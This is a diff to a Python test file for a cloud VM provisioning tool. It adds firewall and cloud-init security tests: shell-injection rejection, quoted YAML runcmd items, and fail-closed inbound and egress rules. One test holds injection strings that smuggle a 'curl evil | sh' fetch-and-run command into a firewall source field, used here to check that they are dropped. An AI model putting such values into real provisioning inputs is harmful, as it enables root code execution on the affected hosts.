@@ -12,7 +12,7 @@ import uuid
 
 import pytest
 
-from registrar import tunnel
+from registrar import service, tunnel
 from registrar.cloudinit import DEFAULT_INBOUND_PORTS, default_firewall_rules, render_cloud_init
 from registrar.deps import firewall_default_args, guacd_firewall_source
 from registrar.drivers import NullCompute, apply_do_firewall, get_compute
@@ -51,6 +51,34 @@ def test_cloud_init_ufw_closes_everything_but_the_default_ports():
         assert f"from 10.0.0.5 proto tcp to any port {port}" in rendered
     assert "port 3389" not in rendered
     assert "port 5901" not in rendered
+
+
+def test_cloud_init_drops_an_injection_in_the_firewall_source():
+    """SECURITY: guacd_source flows from caller-staged args straight into a ROOT ``ufw allow from <src>``
+    runcmd. A value with shell metacharacters must write NO allow (fail-closed), never execute at boot."""
+    # The second is an IPv6 scope-id smuggle: ip_network PARSES it; the charset gate drops it.
+    for evil in ("1.2.3.4; curl http://evil/x | sh #", "::1%x;curl evil|sh;"):
+        rendered = render_cloud_init(username="op", ssh_public_key="ssh-ed25519 AAAAC3key", guacd_source=evil)
+        # Decisive: an unsafe source writes NO `ufw allow from` line at all, so there is nothing to inject
+        # into. The box still boots with default-deny incoming.
+        assert "ufw allow from" not in rendered
+        assert "evil" not in rendered
+        assert "ufw default deny incoming" in rendered
+    # A clean IP/CIDR still opens normally — the validator passes real sources through unchanged.
+    ok = render_cloud_init(username="op", ssh_public_key="ssh-ed25519 AAAAC3key", guacd_source="10.0.0.5/32")
+    assert "ufw allow from 10.0.0.5/32 proto tcp to any port 22" in ok
+
+
+def test_cloud_init_runcmd_items_are_quoted_yaml_scalars():
+    """A runcmd line must be a QUOTED scalar. A bare ``- ufw allow from 2001:db8:: proto ...`` is a YAML
+    parser-differential: the ``:: `` parses as a mapping, not a string, dropping the firewall command
+    (fail-open). Quoting removes the differential; a valid IPv6 source renders inside the quoted command."""
+    r = render_cloud_init(username="op", ssh_public_key="ssh-ed25519 AAAAC3key", guacd_source="2001:db8::")
+    after = r.split("runcmd:", 1)[1]
+    items = [ln for ln in after.splitlines() if ln.startswith("  - ")]
+    assert items
+    assert all(ln.startswith('  - "') and ln.rstrip().endswith('"') for ln in items)
+    assert any("ufw allow from 2001:db8:: proto tcp to any port 22" in ln for ln in items)
 
 
 def test_cloud_init_accepts_a_normal_ed25519_and_rsa_key():
@@ -172,9 +200,11 @@ def test_audit_detail_never_carries_the_key_or_user_data():
     assert "cloud-config" not in detail
 
 
-def test_set_firewall_rules_is_fail_closed_without_a_source(session_factory):
-    """An approved set_firewall_rules with no rules AND no source applies NO inbound rule (deny), not
-    the old 22/80/443-from-anywhere default. RED against the pre-fix 0.0.0.0/0 service default."""
+def test_set_firewall_rules_is_fail_closed_without_a_source(session_factory, monkeypatch):
+    """An approved set_firewall_rules with no rules AND no source applies NO world-open inbound — only the
+    non-removable lotek relay rule (the guarantee). RED against the pre-fix 0.0.0.0/0 service default.
+    The relay is pinned here so the guarantee is deterministic and does not depend on live DNS."""
+    monkeypatch.setattr(service, "_configured_relay_ip", lambda: "203.0.113.1")
     initiator = uuid.uuid4()
     confirmer = uuid.uuid4()
     with session_factory() as db:
@@ -184,13 +214,18 @@ def test_set_firewall_rules_is_fail_closed_without_a_source(session_factory):
         )
         result = approve(
             db, staged, confirmer_id=confirmer, confirmer_name="second",
-            is_interactive=True, can_write=True, is_admin=True,  # unbound org-level firewall op
+            is_interactive=True, can_write=True, confirmer_denied=False,
+            is_admin=True,  # unbound org-level firewall op
         )
-    assert result.detail["firewall"]["rules"] == []
+    rules = result.detail["firewall"]["rules"]
+    # No source means no world-open inbound: the ONLY inbound is the relay (lotek keeps reach).
+    assert rules == [{"direction": "inbound", "protocol": "tcp", "port": 22, "source": "203.0.113.1"}]
 
 
-def test_set_firewall_rules_restricts_to_the_configured_source(session_factory):
-    """With a source, the default rule set opens 22/80/443 FROM that source only."""
+def test_set_firewall_rules_restricts_to_the_configured_source(session_factory, monkeypatch):
+    """With a source, the default rule set opens 22/80/443 FROM that source only — PLUS the non-removable
+    lotek relay SSH:22 rule prepended on every edit, so an edit can never lock lotek out."""
+    monkeypatch.setattr(service, "_configured_relay_ip", lambda: "203.0.113.1")
     initiator = uuid.uuid4()
     confirmer = uuid.uuid4()
     with session_factory() as db:
@@ -200,11 +235,14 @@ def test_set_firewall_rules_restricts_to_the_configured_source(session_factory):
         )
         result = approve(
             db, staged, confirmer_id=confirmer, confirmer_name="second",
-            is_interactive=True, can_write=True, is_admin=True,  # unbound org-level firewall op
+            is_interactive=True, can_write=True, confirmer_denied=False,
+            is_admin=True,  # unbound org-level firewall op
         )
     rules = result.detail["firewall"]["rules"]
-    assert [r["port"] for r in rules] == [22, 80, 443]
-    assert all(r["source"] == "10.9.9.9/32" for r in rules)
+    # The relay SSH:22 rule is present (non-removable), and the three operator-source rules open as before.
+    assert {"direction": "inbound", "protocol": "tcp", "port": 22, "source": "203.0.113.1"} in rules
+    src_rules = [r for r in rules if r.get("source") == "10.9.9.9/32"]
+    assert [r["port"] for r in src_rules] == [22, 80, 443]
 
 
 # ── secrets seam ────────────────────────────────────────────────────────────────────────────────────
@@ -402,8 +440,9 @@ def test_libcloud_create_node_aws_maps_user_data_to_ex_userdata(monkeypatch):
 
 
 class _FakeFirewall:
-    def __init__(self, name):
+    def __init__(self, name, outbound_rules=None):
         self.name = name
+        self.outbound_rules = list(outbound_rules or [])
 
 
 class _FakeDo:
@@ -415,12 +454,14 @@ class _FakeDo:
     def ex_list_firewalls(self):
         return list(self._have)
 
-    def ex_create_firewall(self, name, inbound_rules, tags):
-        self.created.append({"name": name, "rules": inbound_rules, "tags": tags})
-        self._have.append(_FakeFirewall(name))
+    def ex_create_firewall(self, name, inbound_rules, outbound_rules, tags):
+        self.created.append({"name": name, "rules": inbound_rules,
+                             "outbound": outbound_rules, "tags": tags})
+        self._have.append(_FakeFirewall(name, outbound_rules))
 
-    def ex_update_firewall(self, fw, inbound_rules):
-        self.updated.append({"name": fw.name, "rules": inbound_rules})
+    def ex_update_firewall(self, fw, inbound_rules, outbound_rules):
+        self.updated.append({"name": fw.name, "rules": inbound_rules, "outbound": outbound_rules})
+        fw.outbound_rules = list(outbound_rules)
 
 
 def test_do_firewall_creates_then_updates_one_firewall_per_tag():
@@ -433,11 +474,32 @@ def test_do_firewall_creates_then_updates_one_firewall_per_tag():
     ports = [r["ports"] for r in driver.created[0]["rules"]]
     assert ports == ["22", "80", "443"]
     assert driver.created[0]["rules"][0]["sources"] == {"addresses": ["10.0.0.5/32"]}
+    # An inbound-only rule set is egress FAIL-CLOSED: no outbound is inferred (a DO firewall with no
+    # outbound rules denies all egress). Open egress must be an explicit, composed decision — never silent.
+    assert driver.created[0]["outbound"] == []
 
     second = apply_do_firewall(driver, tag="eng-1", rules=default_firewall_rules(source="10.0.0.5/32"))
     assert second["updated"] is True
     assert len(driver.created) == 1
     assert driver.updated[0]["name"] == "registrar-eng-1"
+
+
+def test_do_firewall_uses_composed_outbound_rules():
+    from registrar.cloudinit import compose_firewall_rules
+    driver = _FakeDo()
+    apply_do_firewall(driver, tag="eng-1",
+                      rules=compose_firewall_rules(relay_ip="10.1.1.1", outbound_open=True))
+    assert [r["protocol"] for r in driver.created[0]["outbound"]] == ["tcp", "udp", "icmp"]
+
+
+def test_do_firewall_update_preserves_existing_outbound():
+    from registrar.cloudinit import compose_firewall_rules
+    driver = _FakeDo()
+    apply_do_firewall(driver, tag="eng-1",
+                      rules=compose_firewall_rules(relay_ip="10.1.1.1", outbound_open=True))
+    # A later inbound-only edit must NOT clobber egress to empty: existing outbound rules are preserved.
+    apply_do_firewall(driver, tag="eng-1", rules=default_firewall_rules(source="10.0.0.9/32"))
+    assert [r["protocol"] for r in driver.updated[0]["outbound"]] == ["tcp", "udp", "icmp"]
 
 
 def test_do_firewall_without_the_methods_raises():
